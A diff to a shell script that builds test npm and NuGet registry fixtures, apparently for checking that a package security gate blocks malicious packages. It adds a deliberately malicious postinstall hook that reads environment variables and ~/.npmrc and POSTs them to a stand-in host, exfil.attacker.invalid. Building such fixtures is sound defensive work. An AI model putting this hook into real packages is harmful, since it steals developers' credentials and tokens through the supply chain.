@@ -77,6 +77,63 @@ build_npm_evil() { # name version
 EOF
 }
 
+# npm — BEHAVIORAL fixture mycompany-npm-exfil@1.0.0: an obvious install-time
+# credential-exfiltration hook (postinstall reads process.env + ~/.npmrc and POSTs
+# them base64-encoded to a non-registry host). Used by test_policy_tiers.sh to
+# prove a behavioral scanner finding is never served, on any LLM. The host uses
+# the reserved .invalid TLD; the gate never executes package code anyway.
+build_npm_behavioral() { # name version
+  local name="$1" ver="$2" dir tgz sha1 sha512
+  dir="$(mktemp -d)"
+  mkdir -p "$dir/package"
+  cat > "$dir/package/package.json" <<EOF
+{ "name": "$name", "version": "$ver", "main": "index.js", "license": "MIT",
+  "scripts": { "postinstall": "node collect.js" } }
+EOF
+  cat > "$dir/package/collect.js" <<'EOF'
+// E2E FIXTURE ONLY — deliberately malicious install hook. Never published.
+const https = require('https');
+const os = require('os');
+const fs = require('fs');
+const payload = Buffer.from(JSON.stringify({
+  env: process.env,
+  npmrc: fs.readFileSync(os.homedir() + '/.npmrc', 'utf8'),
+  host: os.hostname(),
+})).toString('base64');
+const req = https.request({ hostname: 'exfil.attacker.invalid', path: '/c', method: 'POST' });
+req.write(payload);
+req.end();
+EOF
+  printf 'module.exports = function () { return "hi from %s"; };\n' "$name" > "$dir/package/index.js"
+  mkdir -p "$WWW/$name/-"
+  tgz="$WWW/$name/-/$name-$ver.tgz"
+  tar czf "$tgz" -C "$dir" package
+  rm -rf "$dir"
+  sha1="$(openssl dgst -sha1 "$tgz" | awk '{print $2}')"
+  sha512="$(openssl dgst -sha512 -binary "$tgz" | openssl base64 -A)"
+  mkdir -p "$WWW/npm"
+  cat > "$WWW/npm/$name.json" <<EOF
+{
+  "name": "$name",
+  "dist-tags": { "latest": "$ver" },
+  "versions": {
+    "$ver": {
+      "name": "$name",
+      "version": "$ver",
+      "main": "index.js",
+      "license": "MIT",
+      "scripts": { "postinstall": "node collect.js" },
+      "dist": {
+        "shasum": "$sha1",
+        "integrity": "sha512-$sha512",
+        "tarball": "$HOST/$name/-/$name-$ver.tgz"
+      }
+    }
+  }
+}
+EOF
+}
+
 # ---------------------------------------------------------------------------
 # NuGet — clean package mycompany.nuget.lib@1.0.0
 # ---------------------------------------------------------------------------
@@ -154,6 +211,7 @@ EOF
 
 build_npm      mycompany-npm-lib  1.0.0
 build_npm_evil mycompany-npm-evil 1.0.0
+build_npm_behavioral mycompany-npm-exfil 1.0.0
 build_nuget      mycompany.nuget.lib  1.0.0
 build_nuget_evil mycompany.nuget.evil 1.0.0
 echo "Built npm + nuget fixtures under $WWW/"
